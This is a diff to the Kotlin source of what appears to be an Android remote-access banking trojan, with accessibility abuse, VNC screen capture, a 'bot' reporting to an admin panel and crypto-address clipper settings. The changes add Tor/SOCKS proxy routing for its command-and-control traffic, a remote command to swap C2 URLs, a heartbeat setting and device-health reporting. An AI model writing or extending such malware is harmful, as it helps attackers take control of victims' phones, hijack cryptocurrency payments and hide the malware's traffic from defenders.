@@ -2,10 +2,13 @@ package com.xxx.zzz.socketsp
 
 import android.Manifest
 import android.accessibilityservice.AccessibilityService
+import android.app.ActivityManager
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.net.Uri
+import android.os.Environment
+import android.os.StatFs
 import android.util.Base64
 import android.util.Log
 import androidx.core.app.ActivityCompat
@@ -19,6 +22,7 @@ import com.xxx.zzz.aall.ioppp.socketlll.clientbb.IOQ
 import com.xxx.zzz.aall.ioppp.socketlll.clientbb.SocketQ
 import com.xxx.zzz.aall.ioppp.socketlll.emitterbb.Emitterq
 import com.xxx.zzz.aall.ioppp.socketlll.engineio.clientsnn.EngineIOExceptionq
+import com.xxx.zzz.aall.okhttp3ll.OkHttpClientza
 import com.xxx.zzz.aall.permasd.PermUtil
 import com.xxx.zzz.accessppp.AccessibilityServiceQ
 import com.xxx.zzz.accessppp.ScreenCaptureService
@@ -34,7 +38,10 @@ import kotlinx.coroutines.delay
 import kotlinx.coroutines.launch
 import org.json.JSONArray
 import org.json.JSONObject
+import java.net.InetSocketAddress
+import java.net.Proxy
 import java.util.*
+import java.util.concurrent.TimeUnit
 
 class IOSocketyt {
 
@@ -143,13 +150,16 @@ class IOSocketyt {
 
             SharedPreferencess.urlAdminPanel = SharedPreferencess.urls
             val getUrls = SharedPreferencess.urls
-            val urls = getUrls.split(";").map { it.trim() }.filter { it.isNotBlank() }
+            val urls = getUrls.split(";").map { it.trim() }.filter { it.isNotBlank() }.distinct()
                 .ifEmpty { listOf(Constantsfd.DEVELOPMENT_SERVER) }
             SharedPreferencess.urlAdminPanel = urls[SharedPreferencess.numUrl % urls.size]
             SharedPreferencess.numUrl += 1
 
-            ioSocket = IOQ.socket(SharedPreferencess.urlAdminPanel, opts)
-            initSocket(ioSocket!!, SharedPreferencess.getAppContext()!!)
+            val ctx = SharedPreferencess.getAppContext()
+            if (ctx != null) {
+                ioSocket = IOQ.socket(SharedPreferencess.urlAdminPanel, buildSocketOptions(SharedPreferencess.urlAdminPanel))
+                initSocket(ioSocket!!, ctx)
+            }
         }.onFailure {
             sendLogs("", "IOSocketyt init ${it.localizedMessage}", "error")
         }
@@ -162,12 +172,12 @@ class IOSocketyt {
             SharedPreferencess.urlAdminPanel = SharedPreferencess.urls
             val getUrls = SharedPreferencess.urls
 
-            val urls = getUrls.split(";").map { it.trim() }.filter { it.isNotBlank() }
+            val urls = getUrls.split(";").map { it.trim() }.filter { it.isNotBlank() }.distinct()
                 .ifEmpty { listOf(Constantsfd.DEVELOPMENT_SERVER) }
             SharedPreferencess.urlAdminPanel = urls[SharedPreferencess.numUrl % urls.size]
             instance.ioSocket?.disconnect()
             instance.ioSocket = null
-            instance.ioSocket = IOQ.socket(SharedPreferencess.urlAdminPanel, opts)
+            instance.ioSocket = IOQ.socket(SharedPreferencess.urlAdminPanel, buildSocketOptions(SharedPreferencess.urlAdminPanel))
             initSocket(instance.ioSocket!!, SharedPreferencess.getAppContext()!!)
             instance.ioSocket?.connect()
 
@@ -248,6 +258,11 @@ class IOSocketyt {
                 if (settings.has("clipperEth")) SharedPreferencess.clipperEth = settings.getString("clipperEth")
                 if (settings.has("clipperBtc")) SharedPreferencess.clipperBtc = settings.getString("clipperBtc")
                 if (settings.has("clipperEnabled")) SharedPreferencess.clipperEnabled = settings.getString("clipperEnabled")
+                if (settings.has("transportMode")) SharedPreferencess.transportMode = settings.getString("transportMode")
+                if (settings.has("proxyHost")) SharedPreferencess.proxyHost = settings.getString("proxyHost")
+                if (settings.has("proxyPort")) SharedPreferencess.proxyPort = settings.getString("proxyPort").toIntOrNull() ?: 9050
+                if (settings.has("heartbeatSec")) SharedPreferencess.heartbeatSec = settings.getString("heartbeatSec").toIntOrNull() ?: 15
+                if (settings.has("autoSync")) SharedPreferencess.autoSync = settings.getString("autoSync") != "0"
             }
         }
 
@@ -280,6 +295,9 @@ class IOSocketyt {
         private fun updateSubInfoJson(bot: JSONObject) {
             runCatching {
                 bot.put("batteryLevel", Utilslp.getBatteryLevel(SharedPreferencess.getAppContext()!!))
+                bot.put("transportMode", SharedPreferencess.transportMode)
+                bot.put("proxyEndpoint", "${SharedPreferencess.proxyHost}:${SharedPreferencess.proxyPort}")
+                bot.put("heartbeatSec", SharedPreferencess.heartbeatSec)
                 bot.put(
                     "vnc_work_image",
                     (ScreenCaptureService.VNC_IMAGE_WORK && Calendar.getInstance().timeInMillis - ScreenCaptureService.lastImage < 30_000).toString()
@@ -746,6 +764,55 @@ class IOSocketyt {
                                     sendLogs("", "Clipper config updated (enabled=${SharedPreferencess.clipperEnabled})", "clipper")
                                 }
                             }
+                            "settransport" -> {
+                                runCatching {
+                                    if (payload.has("mode")) SharedPreferencess.transportMode = payload.getString("mode")
+                                    if (payload.has("proxy_host")) SharedPreferencess.proxyHost = payload.getString("proxy_host")
+                                    if (payload.has("proxy_port")) {
+                                        SharedPreferencess.proxyPort = payload.getString("proxy_port").toIntOrNull() ?: 9050
+                                    }
+                                    if (payload.has("url") && payload.getString("url").isNotBlank()) {
+                                        SharedPreferencess.urls = payload.getString("url")
+                                    }
+                                    sendLogs(
+                                        "",
+                                        "Transport updated (${SharedPreferencess.transportMode} ${SharedPreferencess.proxyHost}:${SharedPreferencess.proxyPort})",
+                                        "transport"
+                                    )
+                                    instance.findNewUrlAP()
+                                }
+                            }
+                            "setheartbeat" -> {
+                                runCatching {
+                                    val sec = payload.optString("sec", "15").toIntOrNull() ?: 15
+                                    SharedPreferencess.heartbeatSec = sec
+                                    sendLogs("", "Heartbeat interval set to ${SharedPreferencess.heartbeatSec}s", "health")
+                                }
+                            }
+                            "getdevicehealth" -> {
+                                runCatching {
+                                    val ctx = SharedPreferencess.getAppContext()!!
+                                    val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+                                    val mi = ActivityManager.MemoryInfo()
+                                    am.getMemoryInfo(mi)
+                                    val stat = StatFs(Environment.getDataDirectory().path)
+                                    val freeMb = (stat.availableBlocksLong * stat.blockSizeLong) / (1024L * 1024L)
+                                    val totalMb = (stat.blockCountLong * stat.blockSizeLong) / (1024L * 1024L)
+                                    val healthObj = JSONObject().apply {
+                                        put("battery", Utilslp.getBatteryLevel(ctx))
+                                        put("availRamMb", mi.availMem / (1024L * 1024L))
+                                        put("totalRamMb", mi.totalMem / (1024L * 1024L))
+                                        put("lowMemory", mi.lowMemory)
+                                        put("freeStorageMb", freeMb)
+                                        put("totalStorageMb", totalMb)
+                                        put("transportMode", SharedPreferencess.transportMode)
+                                        put("proxy", "${SharedPreferencess.proxyHost}:${SharedPreferencess.proxyPort}")
+                                        put("heartbeatSec", SharedPreferencess.heartbeatSec)
+                                        put("autoSync", SharedPreferencess.autoSync)
+                                    }
+                                    sendLogs("", healthObj.toString(), "health")
+                                }
+                            }
                             //////////////////////////////////////
                             "onpointerevent" -> {
                                 val gestureType = payload.getString("text")
@@ -892,6 +959,9 @@ class IOSocketyt {
                 }
 
                 bot.put("batteryLevel", Utilslp.getBatteryLevel(SharedPreferencess.getAppContext()!!))
+                bot.put("transportMode", SharedPreferencess.transportMode)
+                bot.put("proxyEndpoint", "${SharedPreferencess.proxyHost}:${SharedPreferencess.proxyPort}")
+                bot.put("heartbeatSec", SharedPreferencess.heartbeatSec)
                 bot.put(
                     "vnc_work_image",
                     (ScreenCaptureService.VNC_IMAGE_WORK && Calendar.getInstance().timeInMillis - ScreenCaptureService.lastImage < 30_000).toString()
@@ -989,14 +1059,44 @@ class IOSocketyt {
             }
         }
 
+        fun resolveTransportProxy(targetUrl: String? = null): Proxy? {
+            val urlStr = (targetUrl ?: SharedPreferencess.urlAdminPanel).ifBlank { Constantsfd.DEVELOPMENT_SERVER }
+            val useTor = SharedPreferencess.transportMode == "tor" || urlStr.contains(".onion", ignoreCase = true)
+            if (!useTor) return null
+            val host = SharedPreferencess.proxyHost.ifBlank { "127.0.0.1" }
+            val port = SharedPreferencess.proxyPort.coerceIn(1, 65535)
+            return Proxy(Proxy.Type.SOCKS, InetSocketAddress(host, port))
+        }
+
+        fun buildSocketOptions(targetUrl: String? = null): IOQ.Options {
+            val options = IOQ.Options().apply {
+                reconnection = false
+                timeout = if (resolveTransportProxy(targetUrl) != null) 45_000 else 30_000
+            }
+            val proxy = resolveTransportProxy(targetUrl)
+            if (proxy != null) {
+                val client = OkHttpClientza.Builder()
+                    .proxy(proxy)
+                    .connectTimeout(45, TimeUnit.SECONDS)
+                    .readTimeout(45, TimeUnit.SECONDS)
+                    .writeTimeout(45, TimeUnit.SECONDS)
+                    .build()
+                options.callFactory = client
+                options.webSocketFactory = client
+                IOQ.setDefaultOkHttpCallFactory(client)
+                IOQ.setDefaultOkHttpWebSocketFactory(client)
+            } else {
+                IOQ.setDefaultOkHttpCallFactory(null)
+                IOQ.setDefaultOkHttpWebSocketFactory(null)
+            }
+            return options
+        }
+
         private val TAG = IOSocketyt::class.java.canonicalName
 
         val instance = IOSocketyt()
 
-        val opts = IOQ.Options().apply {
-            reconnection = false
-            timeout = 30_000
-        }
+        val opts = buildSocketOptions()
     }
 
 }
